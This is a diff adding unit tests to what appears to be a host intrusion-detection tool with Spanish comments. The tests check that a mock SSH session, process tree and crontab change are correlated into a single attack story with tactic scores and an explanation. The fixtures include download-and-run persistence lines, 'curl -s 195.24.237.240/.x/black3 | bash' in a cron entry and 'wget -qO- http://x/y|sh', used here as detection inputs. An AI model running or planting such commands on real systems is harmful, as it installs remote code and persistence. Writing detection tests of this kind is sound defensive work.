@@ -369,6 +369,71 @@ class SameSweepLogin(unittest.TestCase):
                                                {"tool": "sigstop"}))
 
 
+PROCS = {44232: {"pid": 44232, "ppid": 44100, "start": 9001, "exe": "/var/tmp/.update-logs/Update", "ses": "7"},
+         44100: {"pid": 44100, "ppid": 44000, "start": 9000, "exe": "/usr/bin/bash", "ses": "7"},
+         44000: {"pid": 44000, "ppid": 1, "start": 8999, "exe": "/usr/sbin/sshd", "ses": "7"}}
+
+
+class TheStory(Base):
+    """P0-1/P0-2 (plan definitivo de 0.1.0): los pasos del bot son UNA historia, con su árbol de procesos, su sesión y
+    una puntuación por tácticas; el operador IA y `arx explain` la reciben entera."""
+
+    def setUp(self):
+        super().setUp()
+        p = mock.patch.object(intrusion, "_proc_ctx", lambda pid: PROCS.get(pid))
+        p.start()
+        self.addCleanup(p.stop)
+
+    def test_the_decoy_bot_is_one_story_with_its_chain(self):
+        self.step([login(), bot(), crontab(sev="crit", line="*/30 * * * * curl -s 195.24.237.240/.x/black3 | bash")])
+        stories = [r for r in self.records if r.get("finding_kind") == "story"]
+        self.assertEqual(len(stories), 1)
+        inc = self.incidents()[0]
+        types = {n["type"] for n in inc["graph"]["nodes"]}
+        self.assertEqual(types, {"account", "origin", "session", "process", "program", "file"})
+        rels = {(e["from"].split(":")[0], e["rel"], e["to"].split(":")[0]) for e in inc["graph"]["edges"]}
+        self.assertIn(("session", "started", "proc"), rels)        # la sesión del acceso lanzó el árbol
+        self.assertIn(("proc", "started", "proc"), rels)           # sshd → bash → Update
+        self.assertIn(("proc", "runs", "exe"), rels)
+        self.assertIn(("account", "changed", "file"), rels)        # el crontab
+        story = "\n".join(inc["story"])
+        self.assertIn("Update (44232) ← bash (44100) ← sshd (44000)", story)
+        self.assertIn("sesión de auditoría 7", story)
+        self.assertIn("acceso inicial (25)", story)
+
+    def test_the_score_by_tactics(self):
+        sigs = intrusion.load()                                       # vacío
+        self.assertEqual(sigs["actors"], {})
+        decoy = [{"cls": "access", "sev": 3, "kind": "login_users"}, {"cls": "exec", "sev": 3, "kind": "executables"},
+                 {"cls": "persist", "sev": 4, "kind": "integrity"}]
+        total, by = intrusion.score(decoy)
+        self.assertEqual(by, {"TA0001": 25, "TA0002": 35, "TA0003": 60})
+        self.assertEqual(total, 25 + 35 + 60 + 10)                     # dos tácticas graves: +10 por la cadena
+        self.assertEqual(intrusion.score([decoy[0], {"cls": "exec", "sev": 2, "kind": "executables"}])[0], 35)
+
+    def test_a_growing_story_is_recorded_once_per_change_and_not_contained(self):
+        weak = bot(harm=[tr("runs from a temporary directory")])
+        self.step([login(), weak])                                    # 25 + 10: una historia abierta, nada más
+        self.step([login(), weak], at=30)                             # nada nuevo: no se vuelve a escribir
+        stories = [r for r in self.records if r.get("finding_kind") == "story"]
+        self.assertEqual([(r["sev"], r["revision"]) for r in stories], [("med", False)])
+        self.step([login(), weak, crontab()], at=60)                 # crece: la misma historia, revisada
+        stories = [r for r in self.records if r.get("finding_kind") == "story"]
+        self.assertEqual([(r["sev"], r["revision"]) for r in stories], [("med", False), ("med", True)])
+        self.assertEqual(self.locked, [])
+
+    def test_explain_and_the_ai_dossier_get_the_whole_story(self):
+        from arx.ai import operator
+        from arx.modules import explain
+        self.step([login(), bot()])
+        fp = response.fingerprint(bot())
+        text = explain.render({"fp": fp, "sev": "high", "detail": "nuevo en executables", "at": "x", "tier": 1}, [])
+        self.assertIn("parte de la historia de un ataque", text)
+        extra = operator._story_extra(bot())
+        self.assertEqual(extra["attack_story.score"][1], "arx")
+        self.assertTrue(all(v[1] == "attacker_writable" for k, v in extra.items() if k != "attack_story.score"))
+
+
 class DownloadAndRun(unittest.TestCase):
     def test_lines(self):
         for line in ("*/30 * * * * curl -s 195.24.237.240/.x/black3 | bash", "@reboot wget -qO- http://x/y|sh",
